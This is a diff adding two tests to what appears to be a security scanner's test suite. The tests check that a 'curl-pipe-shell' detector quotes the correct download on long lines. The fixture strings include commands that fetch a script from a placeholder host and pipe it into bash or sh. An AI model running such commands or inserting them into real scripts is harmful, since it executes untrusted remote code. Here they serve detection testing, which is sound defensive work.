@@ -708,6 +708,18 @@ test("a long line quotes the download inside a substitution, past the text befor
   expect(found?.detail).toContain(download);
 });
 
+test("a long line quotes the substitution that runs the download, not an earlier one", () => {
+  const text = `X=$(printf curl) Y=${"a".repeat(300)} bash <(wget -qO- https://x.invalid/i.sh)\n`;
+  const [found] = findingsFor("curl-pipe-shell", file("install.sh", text));
+  expect(found?.detail).toContain("wget -qO- https://x.invalid/i.sh");
+});
+
+test("a long line quotes the download piped to the shell, not an earlier download", () => {
+  const text = `curl -o a.txt https://x.invalid/a.txt ${"a".repeat(300)} | wget -qO- -i - | sh\n`;
+  const [found] = findingsFor("curl-pipe-shell", file("install.sh", text));
+  expect(found?.detail).toContain("wget -qO- -i - | sh");
+});
+
 const savedAndRunLines = (target: (index: number) => string) => {
   const downloads = Array.from(
     { length: 2_000 },
